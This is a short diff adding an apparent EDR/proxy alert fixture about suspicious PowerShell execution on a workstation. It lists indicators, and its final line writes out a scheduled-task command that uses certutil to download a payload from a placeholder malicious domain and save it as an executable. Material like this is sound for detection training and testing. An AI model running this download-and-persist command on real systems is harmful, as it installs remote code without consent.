@@ -1,0 +1,12 @@
+[ALERT] EDR & Proxy Suspicious Execution Detected
+Timestamp: 2026-12-01T14:50:00Z
+Source Host: WKSTN-FIN-04 (192.168.1.45)
+User: m.khateb
+
+Process: powershell.exe -NoP -W Hidden -EncodedCommand VwByAGkAdABlAC0ASABvAHMAdAAgACIASABlAGwAbABvACAAUwBPAEMAIAAtACAAUwB0AGEAZwBlACAAMQAiAA==
+
+Observed Network & File Indicators:
+- External IP: 8.8.8.8
+- Defanged C2 Domain: hxxp://malicious-update-check[.]com/payload.bin
+- Dropped File SHA256: 275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f
+- Scheduled Task created via schtasks /create /tn "WinUpdateSync" /tr "cmd.exe /c certutil -urlcache -split -f http://malicious-update-check.com/payload.bin C:\ProgramData\sync.exe"
